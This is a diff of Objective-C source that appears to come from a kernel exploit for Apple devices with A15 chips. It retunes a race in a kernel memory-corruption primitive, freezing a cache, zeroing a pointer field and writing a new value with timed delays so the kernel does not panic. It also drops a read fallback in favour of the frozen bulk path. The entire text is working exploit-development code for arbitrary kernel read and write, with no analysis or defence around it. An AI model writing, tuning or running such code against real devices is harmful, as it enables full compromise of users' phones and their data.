@@ -4284,9 +4284,9 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                                      value:value loadResult:&maxResult
                                      error:error];
     } else if (_profile->hwxCPUSubtype == 5) {
-        // A15: freeze the cache so the kernel cannot observe the transient
-        // zero, then compose the pointer with zero+max.
-        route = @"a15-frozen-zero-max";
+        // A15: freeze, zero, delay, max. The delay lets the frozen cache
+        // settle so the kernel does not observe the transient NULL.
+        route = @"a15-frozen-delayed-zero-max";
         NSError *freezeError = nil;
         BOOL frozen = [self write64MaxAtAddress:_bulkReadControl
                                           value:UINT64_MAX
@@ -4301,11 +4301,16 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         }
         [self emit:@"KBULK POINTER freeze held for A15 retarget"];
         [self flushTranscriptDurably];
-        issued = [self bootstrapWrite64AtAddress:_bulkReadControl + 0x18
-                                           value:value
-                                  zeroLoadResult:&zeroResult
-                                   maxLoadResult:&maxResult
-                                           error:error];
+        usleep(50000);
+        issued = [self zero64AtAddress:_bulkReadControl + 0x18
+                            loadResult:&zeroResult error:error];
+        if (issued) {
+            usleep(20000);
+            issued = [self write64MaxAtAddress:_bulkReadControl + 0x18
+                                         value:value
+                                    loadResult:&maxResult
+                                         error:error];
+        }
     } else if (UsesComposedExactWrite(_profile)) {
         route = ComposedExactWriteRoute(_profile);
         // The acknowledgement cache treats the pointer field as data, so it
@@ -4346,15 +4351,14 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                    output:(void *)output
                      size:(size_t)size
                     error:(NSError **)error {
-    // A15: the bulk pointer retarget races with the kernel and panics.
-    // The sealed read carrier is proven on this device, so use it.
+    // A15: sealed read carrier is incompatible (error 59). Use the bulk
+    // cache but freeze it and delay between zero and max so the kernel
+    // never observes a NULL pointer.
     if (_profile->hwxCPUSubtype == 5) {
         [self emit:[NSString stringWithFormat:
-            @"KBULK A15 sealed-read fallback address=%@ size=0x%zx",
+            @"KBULK A15 frozen-bulk address=%@ size=0x%zx",
             Hex64(address), size]];
         [self flushTranscriptDurably];
-        return [self cleanReadAtAddress:address output:output
-                                   size:size error:error];
     }
     if (!_bulkReadSessionActive) {
         return [self fail:@"bulk read requested without an open session"
